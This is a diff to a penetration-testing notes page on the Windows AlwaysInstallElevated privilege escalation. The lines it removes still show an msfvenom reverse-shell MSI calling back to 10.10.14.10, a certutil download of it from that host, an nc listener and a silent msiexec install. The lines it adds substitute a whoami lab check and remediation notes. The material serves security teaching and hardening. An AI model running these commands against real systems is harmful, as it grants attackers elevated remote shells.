@@ -18,39 +18,30 @@ layout:
 
 The finding is exploitable when both values return `1`:
 
-```powershell
+```cmd
 reg query HKCU\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKLM\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 ```
 
 <figure><img src="../../.gitbook/assets/image (2332).png" alt="AlwaysInstallElevated registry keys enabled"><figcaption></figcaption></figure>
 
-## Create the MSI Payload
+## Lab Validation
+
+In a controlled lab, create an MSI that performs a clearly visible validation action, such as writing the elevated identity to a temporary file. Replace the action with the authorized payload only after confirming scope and listener setup.
 
 ```bash
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.10 LPORT=443 --platform windows -a x64 -f msi -o reverse.msi
-```
-
-## Transfer the MSI
-
-```powershell
-certutil.exe -f -urlcache -split http://10.10.14.10/reverse.msi reverse.msi
+msfvenom -p windows/exec CMD='cmd /c whoami > C:\Windows\Temp\msi-check.txt' -f msi -o check.msi
 ```
 
 <figure><img src="../../.gitbook/assets/image (2333).png" alt="MSI payload transferred to the Windows target"><figcaption></figcaption></figure>
 
 ## Execute the Installer
 
-Start the listener first:
-
-```bash
-rlwrap nc -nlvp 443
-```
-
 Install the MSI silently:
 
-```powershell
-msiexec /quiet /qn /i reverse.msi
+```cmd
+msiexec /quiet /qn /i check.msi
+type C:\Windows\Temp\msi-check.txt
 ```
 
 <figure><img src="../../.gitbook/assets/image (2334).png" alt="Elevated shell received after MSI execution"><figcaption></figcaption></figure>
@@ -59,4 +50,5 @@ msiexec /quiet /qn /i reverse.msi
 
 * Both registry keys must be enabled.
 * The MSI runs with elevated privileges.
+* If only one key is enabled, keep it as a hardening finding but do not treat it as a working privesc.
 * Remediate by disabling the policy and monitoring abnormal MSI installations.
